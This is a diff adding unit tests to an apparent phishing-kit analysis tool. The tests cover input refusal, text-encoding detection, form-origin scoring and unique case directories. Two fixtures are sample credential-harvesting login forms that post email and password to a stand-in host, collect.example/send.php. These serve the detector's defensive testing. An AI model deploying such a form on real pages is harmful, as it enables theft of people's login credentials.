@@ -405,3 +405,114 @@ class EngineSyncTests(unittest.TestCase):
         result = subprocess.run([sys.executable, os.path.join(root, "scripts", "check_engine_sync.py")],
                                 cwd=root, capture_output=True, text=True)
         self.assertEqual(result.returncode, 0, result.stdout + result.stderr)
+
+
+class InputRefusalTests(unittest.TestCase):
+    """A mistyped input gets a sentence, not a traceback and not a clean bill."""
+
+    def setUp(self):
+        from chainfish import cli
+        self.cli = cli
+        self.root = tempfile.mkdtemp(prefix="cf-in-")
+        self.empty = os.path.join(self.root, "empty.html")
+        open(self.empty, "wb").close()
+        self.dir = os.path.join(self.root, "a-directory")
+        os.makedirs(self.dir)
+
+    def tearDown(self):
+        shutil.rmtree(self.root, ignore_errors=True)
+
+    def _run(self, target):
+        cwd = os.getcwd()
+        work = tempfile.mkdtemp(prefix="cf-cwd-")
+        os.chdir(work)
+        try:
+            return self.cli.main(["analyze", target, "--quiet"])
+        finally:
+            os.chdir(cwd)
+            shutil.rmtree(work, ignore_errors=True)
+
+    def test_an_empty_file_is_refused_rather_than_called_clean(self):
+        self.assertEqual(self._run(self.empty), 2)
+
+    def test_a_directory_is_refused_without_a_traceback(self):
+        self.assertEqual(self._run(self.dir), 2)
+
+
+class EncodingTests(unittest.TestCase):
+    """A page saved as UTF-16 is the same page, and its evidence must still verify."""
+
+    PAGE = ('<html><head><title>Sign in</title></head><body>'
+            '<form action="https://collect.example/send.php" method="post">'
+            '<input type="email" name="email"><input type="password" name="pass">'
+            '</form></body></html>')
+
+    def setUp(self):
+        self.root = tempfile.mkdtemp(prefix="cf-enc-")
+
+    def tearDown(self):
+        shutil.rmtree(self.root, ignore_errors=True)
+
+    def test_bom_decides_the_encoding_and_nothing_else_does(self):
+        self.assertEqual(ingest.decode_text(self.PAGE.encode("utf-8"))[1], "utf-8")
+        self.assertEqual(ingest.decode_text(self.PAGE.encode("utf-16"))[1], "utf-16")
+        self.assertEqual(ingest.decode_text(self.PAGE.encode("utf-8-sig"))[1], "utf-8-sig")
+        self.assertEqual(ingest.decode_text(self.PAGE.encode("utf-16"))[0].count("password"), 1)
+
+    def test_a_utf16_page_keeps_its_evidence_verifiable(self):
+        path = os.path.join(self.root, "utf16.html")
+        with open(path, "wb") as fh:
+            fh.write(self.PAGE.encode("utf-16"))
+        case = Case(self.root)
+        art = case.add_bytes(open(path, "rb").read(), source=path, method="test", label="page")
+        text, _enc = ingest.decode_text(open(path, "rb").read())
+        res = analyze.score_and_verdict(analyze.analyse_document(case, art, text))
+        self.assertTrue(any(f.code == "form-harvest" for f in res.findings))
+        self.assertGreaterEqual(res.score, 15, res.headline)
+
+
+class FormOriginTests(unittest.TestCase):
+    """Without the page's own address, a named action host is not a same-site post."""
+
+    def setUp(self):
+        self.root = tempfile.mkdtemp(prefix="cf-org-")
+        self.case = Case(self.root)
+
+    def tearDown(self):
+        shutil.rmtree(self.root, ignore_errors=True)
+
+    def _score(self, page, page_url=None):
+        art = self.case.add_bytes(page.encode(), source="memory", method="test", label="page")
+        return analyze.score_and_verdict(analyze.analyse_document(self.case, art, page, page_url=page_url))
+
+    PAGE = ('<html><body><form action="https://collect.example/send.php" method="post">'
+            '<input name="email"><input type="password" name="pass"></form></body></html>')
+
+    def test_a_named_host_with_no_page_address_counts_as_leaving_the_page(self):
+        res = self._score(self.PAGE)
+        self.assertTrue(any(t.origin_unknown for t in res.harvest_targets))
+        self.assertGreaterEqual(res.score, 15)
+        self.assertNotIn("Nothing in this document looks like a phishing kit", res.headline)
+
+    def test_giving_the_page_address_settles_it_as_same_origin(self):
+        res = self._score(self.PAGE, page_url="https://collect.example/login")
+        self.assertFalse(any(t.origin_unknown for t in res.harvest_targets))
+        self.assertFalse(any(t.cross_origin for t in res.harvest_targets))
+
+
+class CaseRootTests(unittest.TestCase):
+    """Two analyses in the same second are two packs, not one mixed pack."""
+
+    def test_a_second_analysis_in_the_same_second_gets_its_own_directory(self):
+        from chainfish import cli
+        cwd = os.getcwd()
+        work = tempfile.mkdtemp(prefix="cf-root-")
+        os.chdir(work)
+        try:
+            first = cli._new_case_root(None)
+            second = cli._new_case_root(None)
+            self.assertNotEqual(first, second)
+            self.assertTrue(os.path.isdir(first) and os.path.isdir(second))
+        finally:
+            os.chdir(cwd)
+            shutil.rmtree(work, ignore_errors=True)
